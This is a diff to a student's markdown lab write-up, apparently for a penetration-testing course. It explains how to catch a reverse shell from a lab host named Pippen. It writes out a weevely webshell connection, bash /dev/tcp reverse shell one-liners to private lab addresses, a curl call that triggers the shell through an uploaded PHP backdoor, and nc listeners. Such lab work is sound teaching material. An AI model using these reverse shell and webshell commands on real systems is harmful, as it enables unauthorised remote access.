@@ -41,7 +41,7 @@ ls /
 <img width="655" alt="Deliverable 1" src="https://user-images.githubusercontent.com/60114072/200021099-8a4233da-147e-4187-9b35-3f08287c09e5.png">
 
 ### Deliverable 2.  Try this out on Pippen by leveraging an uploaded webshell or reverse shell on pippen to run a similar command to connect back to a listener.  You may need to upload a small shell script to make this happen, particularly if you are using the simple-backdoor.php script.  Provide a screenshot similar to the one below that shows you invoking the reverse shell on the target via curl or your web browser and catching the connection on your kali box.
-* run ```ifconfig``` to find your wg0 address
+* run ```ip a``` to find your inet address
 <img width="573" alt="Deliverable 2a" src="https://user-images.githubusercontent.com/60114072/200026397-7761897b-5d12-4323-8bef-2b3846b97265.png">
 
 * Open Pippin back up with weevely in a new terminal page
@@ -50,10 +50,32 @@ weevely http://10.0.5.25/upload/sarah-backdoor2.php pass
 echo '/bin/bash -i >& /dev/tcp/10.0.99.40/4449 0>&1' > sarah-script.sh
 chmod 777 sarah-script.sh
 ^C
-curl 'http://10.0.5.25/upload/sarah-backdoor2.php?cmd=./sarah-script.sh'  
+```
+* in a second terminal window
+```
 nc -nlvp 4449
+```
+* In the orginal terminal window
+```
+curl 'http://10.0.5.25/upload/sarah-backdoor2.php?cmd=./sarah-script.sh'  
+```
+* In the second terminal window with the nc session
 whoami
 ```
 
 
+
+```
+// Terminal Window 1
+ssh sarah.fornaldes@cyber@10.0.17.200
+```
+```
+// Terminal Window 2
+ip a
+nc -nlvp 4449
+```
+```
+// Terminal Window 1
+/bin/bash -i >& /dev/tcp/10.0.17.106/4449 0>&1
+```
 
